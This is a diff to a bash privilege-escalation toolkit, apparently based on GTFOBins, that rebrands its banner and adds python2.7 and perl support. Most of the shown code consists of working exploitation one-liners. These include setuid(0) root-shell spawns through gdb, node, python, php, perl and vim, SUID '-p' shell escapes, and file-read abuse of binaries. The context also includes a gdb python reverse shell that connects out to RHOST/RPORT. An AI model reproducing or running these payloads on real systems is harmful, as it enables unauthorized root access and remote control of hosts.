@@ -2,8 +2,8 @@
 
 SUPPORTED_FILE_READ_BINARIES=("gdb" "look" "ruby" "python" "python3" "perl" "cp" "vim" "cat" "awk" "openvpn" "gcc" "base32" "base58" "sed" "base64" "arp" "bash" "curl" "more" "neofetch" "git" "dig")
 SUPPORTED_SUDO_BINARIES=("awk" "ash" "chroot" "python3" "apt" "bash" "at" "lua" "choom" "sudo" "php" "pip" "pip3" "tmux" "node" "pexec" "pkexec" "csh" "socat" "dash" "ruby" "python" "ed" "env" "ssh" "expect" "vi" "vim" "mount" "make" "git" "find" "ftp" "perl" "script" "gcc" "cp")
-SUPPORTED_SUID_BINARIES=("ash" "gdb" "bash" "php" "chroot" "node" "pexec" "csh" "dash" "python" "python3" "env" "choom" "expect" "vim" "rvim" "vimdiff" "make" "find")
-SUPPORTED_CAP_BINARIES=("gdb" "node" "php" "python" "python3" "ruby" "view" "vim" "rvim" "vimdiff")
+SUPPORTED_SUID_BINARIES=("ash" "gdb" "bash" "php" "chroot" "node" "pexec" "csh" "dash" "python" "python3" "python2.7" "env" "choom" "expect" "vim" "rvim" "vimdiff" "make" "find")
+SUPPORTED_CAP_BINARIES=("gdb" "node" "php" "python" "python3" "python2.7" "ruby" "view" "vim" "rvim" "vimdiff" "perl")
 SUPPORTED_REV_SHELL_BINARIES=("gdb" "python" "python3" "nc" "bash" "busybox" "perl" "php" "pip" "pip3" "socat" "ksh" "telnet")
 
 CAPABILITIES=("cap_dac_read_search" "cap_dac_override" "cap_chown" "cap_setuid")
@@ -16,12 +16,12 @@ CAP_DESCRIPTION=(
 
 function banner_logo() {
     echo -e "
-\033[0;33m ██████╗ █████╗ ████████╗    ██████╗ ██╗███╗   ██╗ █████╗ ██████╗ ██╗███████╗███████╗\033[0m    \033[0;31m/\_/\ \033[0m                        
-\033[0;33m██╔════╝██╔══██╗╚══██╔══╝    ██╔══██╗██║████╗  ██║██╔══██╗██╔══██╗██║██╔════╝██╔════╝\033[0m   \033[0;31m( o.o ) \033[0m                    
-\033[0;33m██║     ███████║   ██║       ██████╔╝██║██╔██╗ ██║███████║██████╔╝██║█████╗  ███████╗\033[0m    \033[0;31m> ^ <   _ \033[0m                
-\033[0;33m██║     ██╔══██║   ██║       ██╔══██╗██║██║╚██╗██║██╔══██║██╔══██╗██║██╔══╝  ╚════██║\033[0m    \033[0;31m(   )  // \033[0m                 
-\033[0;33m╚██████╗██║  ██║   ██║       ██████╔╝██║██║ ╚████║██║  ██║██║  ██║██║███████╗███████║\033[0m    \033[0;31m(| |)_// \033[0m                    
-\033[0;33m ╚═════╝╚═╝  ╚═╝   ╚═╝       ╚═════╝ ╚═╝╚═╝  ╚═══╝╚═╝  ╚═╝╚═╝  ╚═╝╚═╝╚══════╝╚══════╝\033[0m                          
+\033[0;33m           ██████╗████████╗███████╗ ██████╗     ████████╗ ██████╗  ██████╗ ██╗     ██╗  ██╗██╗████████╗\033[0m
+\033[0;33m          ██╔════╝╚══██╔══╝██╔════╝██╔═══██╗    ╚══██╔══╝██╔═══██╗██╔═══██╗██║     ██║ ██╔╝██║╚══██╔══╝\033[0m
+\033[0;31m█████╗\033[0m    \033[0;33m██║  ███╗  ██║   █████╗  ██║   ██║       ██║   ██║   ██║██║   ██║██║     █████╔╝ ██║   ██║\033[0m       \033[0;31m█████╗\033[0m
+\033[0;31m╚════╝\033[0m    \033[0;33m██║   ██║  ██║   ██╔══╝  ██║   ██║       ██║   ██║   ██║██║   ██║██║     ██╔═██╗ ██║   ██║\033[0m       \033[0;31m╚════╝\033[0m
+\033[0;33m          ╚██████╔╝  ██║   ██║     ╚██████╔╝       ██║   ╚██████╔╝╚██████╔╝███████╗██║  ██╗██║   ██║\033[0m
+\033[0;33m           ╚═════╝   ╚═╝   ╚═╝      ╚═════╝        ╚═╝    ╚═════╝  ╚═════╝ ╚══════╝╚═╝  ╚═╝╚═╝   ╚═╝\033[0m
 "
 }
 
@@ -120,7 +120,8 @@ function modes() {
         case $(basename "${binary#sudo }") in
             gdb) $binary -nx -ex 'python import os; os.setuid(0)' -ex '!sh' -ex quit ;;
             node) $binary -e 'process.setuid(0); require("child_process").spawn("/bin/sh", {stdio: [0, 1, 2]})' ;;
-            python|python3) $binary -c 'import os; os.setuid(0); os.system("/bin/sh")' ;;
+            perl) $binary -e 'use POSIX qw(setuid); POSIX::setuid(0); exec "/bin/sh"' ;;
+            python|python3|python2.7) $binary -c 'import os; os.setuid(0); os.system("/bin/sh")' ;;
             php)
                 CMD="/bin/sh"
                 $binary -r "posix_setuid(0); system('$CMD');" ;;
@@ -130,7 +131,9 @@ function modes() {
             view) $binary -c ':py import os; os.setuid(0); os.execl("/bin/sh", "sh", "-c", "reset; exec sh")' ;;
             vim) $binary -c ':py import os; os.setuid(0); os.execl("/bin/sh", "sh", "-c", "reset; exec sh")' ;;
             vimdiff) $binary -c ':py import os; os.setuid(0); os.execl("/bin/sh", "sh", "-c", "reset; exec sh")' ;;
-            *) return 1 ;;
+            *) 
+                printf '\033[0;31m[X]\033[0m Unsupported binary for capabilities mode: %s\n' "$binary_path" >&2 
+                return 1 ;;
         esac
 
     elif [[ $mode == "fileread" || $mode == "read" || $mode == "file_read" ]]; then
@@ -164,7 +167,9 @@ function modes() {
                 openvpn) $binary --config "$file_to_read" ;;
                 sed) $binary '' "$file_to_read" ;;
                 cp) $binary "$file_to_read" /dev/stdout ;;
-                *) return 1 ;;
+                *) 
+                    printf '\033[0;31m[X]\033[0m Unsupported binary for file read mode: %s\n' "$binary_path" >&2 
+                    return 1 ;;
             esac
         fi
 
@@ -218,7 +223,9 @@ function modes() {
                 export RHOST="$rhost"
                 export RPORT="$rport"
                 $binary -nx -ex 'python import sys,socket,os,pty;s=socket.socket();s.connect((os.getenv("RHOST"),int(os.getenv("RPORT"))));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];pty.spawn("/bin/sh")' -ex quit ;;
-            *) return 1 ;;
+            *) 
+                printf '\033[0;31m[X]\033[0m Unsupported binary for reverse shell mode: %s\n' "$binary_path" >&2 
+                return 1 ;;
         esac
 
     elif [[ $mode == "suidbin" || $mode == "suid" || $mode == "SUID" ]]; then
@@ -231,7 +238,7 @@ function modes() {
             pexec) $binary /bin/sh -p ;;
             csh) $binary -b ;;
             dash) $binary -p ;;
-            python|python3) $binary -c 'import os; os.execl("/bin/sh", "sh", "-p")' ;;
+            python|python3|python2.7) $binary -c 'import os; os.execl("/bin/sh", "sh", "-p")' ;;
             env) $binary /bin/sh -p ;;
             expect) $binary -c 'spawn /bin/sh -p;interact' ;;
             vim) $binary -c ':py import os; os.execl("/bin/sh", "sh", "-pc", "reset; exec sh -p")' ;;
@@ -243,7 +250,9 @@ function modes() {
             find) $binary . -exec /bin/sh -p \; -quit ;;
             choom) $binary -n 0 -- /bin/sh -p ;;
             gdb) $binary -nx -ex 'python import os; os.execl("/bin/sh", "sh", "-p")' -ex quit ;;
-            *) return 1 ;;
+            *) 
+                printf '\033[0;31m[X]\033[0m Unsupported binary for suid mode: %s\n' "$binary_path" >&2 
+                return 1 ;;
         esac
     fi
 
@@ -307,7 +316,7 @@ function list_capabilities() {
 function list_suid_binaries() {
     echo -e "\033[0;33m[+]\033[0m Finding Existing SUID Binaries!...\n"
     echo -e "\033[0;33m-------------------------------------------\033[0m\n"
-    find / -perm -u=s -type f 2>/dev/null; find / -perm -4000 -o- -perm -2000 -o- -perm -6000
+    find / -type f -perm /6000 2>/dev/null
     echo -e "\n\033[0;33m-------------------------------------------\033[0m\n"
 
     local suid_binaries=()
